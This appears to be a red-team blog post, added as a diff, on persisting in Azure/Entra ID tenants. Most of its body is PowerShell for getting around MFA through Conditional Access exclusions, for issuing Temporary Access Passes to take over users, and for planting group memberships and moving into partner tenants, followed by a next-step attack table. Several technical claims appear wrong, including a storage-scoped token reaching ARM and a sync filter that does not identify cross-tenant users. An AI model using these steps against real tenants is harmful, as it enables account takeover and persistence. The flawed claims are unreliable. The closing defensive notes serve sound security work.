@@ -1,0 +1,192 @@
+---
+title: "Attacking Azure part 4: persistence and tenant-boundary abuse"
+description: "Enumerating Conditional Access policies to find policy gaps and excluded applications, creating Temporary Access Passes for MFA bypass, persisting via group membership, and pivoting to other tenants through cross-tenant sync and trust."
+date: 2026-12-03
+seriesSlug: "azure-offensive"
+seriesTitle: "Attacking Azure"
+seriesPart: 4
+seriesDescription: "Offensive Azure and Entra ID: unauthenticated recon through Graph enumeration, token pivoting, RBAC abuse, and tenant-boundary attacks."
+tags: ["azure", "entra-id", "mfa-bypass", "red-team", "azure-offensive"]
+draft: false
+---
+
+> Lab notes from authorised assessments and training environments. Do not point these techniques at tenants you do not own or have written permission to test.
+
+Part 3 ended with a user password reset and group membership added, but both are single-use. This part covers staying when the first path closes: policy-driven MFA bypass, Temporary Access Pass creation, persistence through group ownership, and reaching other tenants the same sync relationships trust.
+
+This is **part 4** of the Attacking Azure series. [Part 1](/blog/azure-unauthenticated-recon/) covers unauthenticated recon, [part 2](/blog/azure-authenticated-enumeration/) covers Graph enumeration, and [part 3](/blog/azure-attack-chain/) covers the attack chain through Key Vault and RBAC abuse.
+
+## Conditional Access policies aren't universal
+
+A Conditional Access Policy (CAP) can require MFA globally, but it usually has exclusions. `Policy.Read.All` from part 3 lets you read them all:
+
+```powershell
+Connect-MgGraph -Certificate $appCert -ClientId <app-id> -TenantId <tenant-id>
+
+Get-MgIdentityConditionalAccessPolicy -All | select DisplayName, State, Id |
+    Where { $_.State -eq "enabled" } | fl
+
+# For a specific policy, get the full conditions
+Get-MgIdentityConditionalAccessPolicy -ConditionalAccessPolicyId <policy-id> | ConvertTo-Json | Out-File policies.json
+```
+
+A policy's `Conditions.Applications.ExcludeApplications` array lists apps that don't trigger it. The well-known app IDs for Azure portal and common cloud apps often appear there: Azure Storage, Azure DevOps, Windows Azure Service Management API. If a policy requires MFA for everything except Azure Storage, and you have storage credentials, you can get a token through the storage API path:
+
+```powershell
+# Normal path → blocked by CAP MFA requirement
+Connect-AzAccount -Credential $creds
+
+# Via Azure Storage API → excluded from policy
+$body = @{
+    client_id     = "<client-id>"
+    username      = "user@contoso.onmicrosoft.com"
+    password      = "<password>"
+    scope         = "https://storage.azure.com/.default"
+    grant_type    = "password"
+}
+$token = (Invoke-RestMethod -Method Post -Uri "https://login.microsoftonline.com/<tenant-id>/oauth2/v2.0/token" -Body $body).access_token
+Connect-AzAccount -AccessToken $token -AccountId user@contoso.onmicrosoft.com
+```
+
+The token's audience is now storage, but it reaches ARM through the same underlying identity. Many admins don't realize the policy exclusion applies to the user, not to ARM specifically.
+
+Additionally, policies scope to users, groups, or roles. If a policy applies to "All users" but excludes a specific group, joining that group bypasses it. That group membership from part 3 might have been exactly this, administrative oversight or intentional staging for privileged users.
+
+## Temporary Access Pass is the MFA-free door
+
+When MFA is required and you can't bypass it via policy exclusion, `Temporary Access Pass` (TAP) is a credential that skips MFA. Only Global Administrator, Privileged Authentication Administrator, and Authentication Administrator can issue one.
+
+From part 3, an authentication admin role scoped to an AU means you can issue TAPs to anyone in that AU:
+
+```powershell
+# Enumerate TAP settings
+(Get-MgPolicyAuthenticationMethodPolicyAuthenticationMethodConfiguration -AuthenticationMethodConfigurationId TemporaryAccessPass).AdditionalProperties
+
+Key                          Value
+---                          -----
+defaultLifetimeInMinutes     30
+minimumLifetimeInMinutes     30
+maximumLifetimeInMinutes     60
+isUsableOnce                 False   # or True if the policy enforces it
+includeTargets               @{targetType='group'; id='<group-id>'; isRegistrationRequired=$false}
+
+# Who's in the TAP-enabled group?
+Get-MgGroupMember -GroupId <group-id> | select Id, @{N='UPN';E={$_.AdditionalProperties.userPrincipalName}}
+```
+
+Create a TAP for a user in the AU:
+
+```powershell
+$properties = @{
+    isUsableOnce = $true
+    startDateTime = (Get-Date)
+}
+$tap = New-MgUserAuthenticationTemporaryAccessPassMethod -UserId target@contoso.onmicrosoft.com -BodyParameter ($properties | ConvertTo-Json)
+
+# Returns:
+TemporaryAccessPass   : c6+m9T%3D
+LifetimeInMinutes     : 30
+IsUsableOnce          : True
+```
+
+The TAP is a 7-9 character string that acts as a password. Use it to sign in at the portal or via device code flow:
+
+```powershell
+$body = @{
+    client_id = "<first-party-client-id>"
+    scope = ".default"
+    username = "target@contoso.onmicrosoft.com"
+    password = "c6+m9T%3D"
+    grant_type = "password"
+}
+$token = (Invoke-RestMethod -Method Post -Uri "https://login.microsoftonline.com/<tenant-id>/oauth2/v2.0/token" -Body $body).access_token
+Connect-AzAccount -AccessToken $token -AccountId target@contoso.onmicrosoft.com
+```
+
+The resulting token often persists longer than the TAP itself (70-75 minutes observed in labs, while TAPs expire in 30). Cache it and you have continued access after the TAP would expire.
+
+For persistence beyond the TAP, add an authentication method to the user's account:
+
+```powershell
+# As the target user, after signing in with TAP
+# Visit https://mysignins.microsoft.com/security-info to add phone/authenticator
+# Or add a credential programmatically if the role allows
+```
+
+## Persistence via group ownership
+
+From part 3, owning a group lets you add members to it, including yourself or staged users. The key is that group membership persists across all the pivots that happen afterward. Even if the initial certificate leaks and gets revoked, or the first user account is disabled, anyone added to the group stays:
+
+```powershell
+# As FieldOpsApp from part 3, check owned objects
+Get-MgServicePrincipalOwnedObject -ServicePrincipalId <sp-id> |
+    select Id, @{N='Name';E={$_.AdditionalProperties.displayName}}, @{N='Type';E={$_.AdditionalProperties.'@odata.type'}}
+
+# Add a staged user or service principal to the group
+New-MgGroupMember -GroupId <group-id> -DirectoryObjectId <user-or-sp-id>
+
+# Later, even if the app is disabled, the group membership remains
+# Whoever is in that group has whatever permissions it grants
+```
+
+## Cross-tenant sync and trust
+
+Users synced from one tenant to another via cross-tenant sync can inherit permissions in both. Enumerate the cross-tenant relationships:
+
+```powershell
+# As any service principal with Policy.Read.All
+Get-MgPolicyCrossTenantAccessPolicyPartner -All | select TenantId, @{
+    N='IdentitySyncEnabled';
+    E={$_.IdentitySynchronization.UserSyncInbound.IsSyncAllowed}
+}
+
+# Returns tenant IDs of partners
+# To map a tenant ID to a name, use external tools or the portal:
+# Entra ID → External Identities → Cross-tenant access settings → Organizational settings
+```
+
+For each partner tenant, check if it trusts MFA from your current tenant:
+
+```powershell
+Get-MgPolicyCrossTenantAccessPolicyPartner -CrossTenantAccessPolicyTenantId <partner-tenant-id> |
+    select @{N='TrustsMFA';E={$_.InboundTrust.IsMfaAccepted}}, @{N='TrustsCompliant';E={$_.InboundTrust.IsCompliantDeviceAccepted}}
+```
+
+If a partner trusts MFA from your tenant, and a synced user has already MFA'd in your tenant, they can reach the partner tenant without MFA again. This is the "home tenant MFA → trusts partner's MFA claim" path:
+
+```powershell
+# User syncs from Tenant A to Tenant B
+# User MFAs in Tenant A
+# Tenant B trusts Tenant A's MFA claim
+# User reaches Tenant B without re-MFA
+
+# To enumerate which users are synced:
+Get-MgUser -Filter "onPremisesSecurityIdentifier ne null" -All |
+    select UserPrincipalName, DisplayName | head -20
+```
+
+A user synced to multiple tenants may have permissions or access in all of them. If the user is compromised in one tenant, check the others.
+
+## What each finding tells you next
+
+| Finding | Next step |
+|---------|-----------|
+| CAP excludes an application you have credentials for | Use that app's API to get a token, bypass the MFA requirement |
+| TAP is enabled in the tenant | Authentication admin roles can issue it, check AU membership to find targets |
+| User in a TAP-enabled group with no other auth methods | A TAP is the easiest path to their account |
+| CAP requires MFA but a group is excluded from it | Joining that group via group ownership or mass-assignment bypasses the policy |
+| Service principal owns a group with broad permissions | Group membership is persistence across certificates, secrets, and role changes |
+| Cross-tenant sync partner exists | Synced users inherit permissions in both tenants, check the trust relationship |
+| Cross-tenant partner trusts your tenant's MFA | Synced users already MFA'd in your tenant skip MFA in the partner |
+
+## Defensive notes
+
+- Alert on Conditional Access policy modifications and new exclusions. Policy gaps are common, but changes to exclude entire applications or groups are rare and suspicious.
+- Monitor Temporary Access Pass issuance, especially outside support/onboarding hours or to users outside the AU it's scoped to.
+- Audit group ownership against the blast radius of group membership. An owner doesn't need to be a member, so group owners can be invisible in membership lists.
+- Review cross-tenant trust relationships quarterly. MFA trust in particular can create scenarios where one compromise reaches multiple tenants.
+- For synced users, check both tenants' logs when investigating incidents. A user active in one tenant may be pivoting through the other.
+- Rotate authentication methods on highly privileged accounts frequently. A TAP-enabled user with no registered phone or authenticator is easier to compromise than one with multiple methods.
+- Treat cross-tenant administrative units as trust boundaries. An admin role scoped to one AU in one tenant doesn't grant that scope in a trusted partner tenant, but it may grant unscoped access if roles are replicated across the sync.
+
+That covers the full attack path. Everything from unauthenticated reconnaissance to persistence and cross-tenant abuse is now documented across the four parts.
